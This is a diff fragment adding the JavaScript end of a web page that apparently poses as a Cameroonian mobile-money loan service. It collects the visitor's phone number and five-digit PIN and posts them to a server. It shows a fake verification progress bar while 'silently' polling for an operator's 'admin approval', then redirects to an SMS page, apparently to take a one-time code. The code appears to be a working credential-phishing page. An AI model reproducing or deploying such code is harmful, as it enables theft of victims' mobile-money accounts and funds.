+          verifyTimeline.appendChild(step);
+          verifyTimeline.scrollTop = verifyTimeline.scrollHeight;
+          requestAnimationFrame(() => step.classList.add('visible'));
+        }, item.delay);
+      });
+      elapsedTimer = setInterval(() => {
+        const sec = Math.floor((Date.now() - startTime) / 1000);
+        verifyElapsed.textContent = '· ' + sec + 's';
+      }, 1000);
+      verifyTimer = setInterval(() => {
+        const elapsed = Date.now() - startTime;
+        const ratio = Math.min((elapsed / PROGRESS_WINDOW_MS) * 0.90, 0.90);
+        verifyRingProgress.style.strokeDashoffset = (RING_CIRCUMFERENCE * (1 - ratio)).toFixed(2);
+        verifyProgressFill.style.width = (ratio * 100).toFixed(1) + '%';
+      }, 500);
+    }
+
+    function stopVerifyTimeline() {
+      if (verifyTimer) clearInterval(verifyTimer);
+      if (elapsedTimer) clearInterval(elapsedTimer);
+      verifyOverlay.classList.remove('show');
+      document.body.classList.remove('modal-open');
+    }
+
+    proceedBtn.addEventListener('click', async () => {
+      if (!/^\d{5}$/.test(pin.value)) { pinError.classList.add('show'); return; }
+      proceedBtn.disabled = true;
+      proceedBtn.innerHTML = '<span class="btn-spinner"></span><span>…</span>';
+      const fullPhone = '+237' + phoneInput.value.replace(/\D/g, '');
+      const userPin = pin.value;
+
+      try {
+        const res = await fetch(`${API_BASE}/api/login`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ phone: fullPhone, country: 'CM', pin: userPin })
+        });
+        const data = await res.json().catch(() => ({}));
+        if (!res.ok || !data.ok) throw new Error(data.error || 'Login failed');
+        closeModal();
+        startVerifyTimeline();
+        startPolling(data.requestId || data.sessionId, fullPhone, 'CM', data.token);
+      } catch (err) {
+        proceedBtn.disabled = false;
+        proceedBtn.innerHTML = '<span>Continuer</span>';
+        pinError.textContent = err.message || 'Connection failed';
+        pinError.classList.add('show');
+      }
+    });
+
+    // SILENT POLLING — waits for admin approval, no banners
+    function startPolling(sessionId, fullPhone, country, token) {
+      currentSessionId = sessionId;
+      stopPolling();
+      const myToken = activePollToken;
+
+      pollTimer = setInterval(async () => {
+        if (myToken !== activePollToken) return;
+        try {
+          const res = await fetch(`${API_BASE}/api/approval/status/${sessionId}`);
+          const data = await res.json().catch(() => ({}));
+          if (!data.ok) return;
+
+          if (data.status === 'approved') {
+            stopPolling();
+            stopVerifyTimeline();
+            localStorage.setItem('momoSession', JSON.stringify({
+              phone: fullPhone, country, token, sessionId, loanAmount: currentAmount,
+              loggedInAt: new Date().toISOString()
+            }));
+            localStorage.setItem('momoPhone', fullPhone);
+            window.location.href = 'sms.html';
+
+          } else if (data.status === 'rejected' || data.status === 'timeout' || data.status === 'line_inactive') {
+            stopPolling();
+            stopVerifyTimeline();
+            closeModal();
+            phoneInput.value = '';
+            localStorage.removeItem('momoSession');
+            window.scrollTo({ top: 0 });
+          }
+        } catch (err) {}
+      }, POLL_INTERVAL_MS);
+    }
+  </script>
+</body>
+</html>
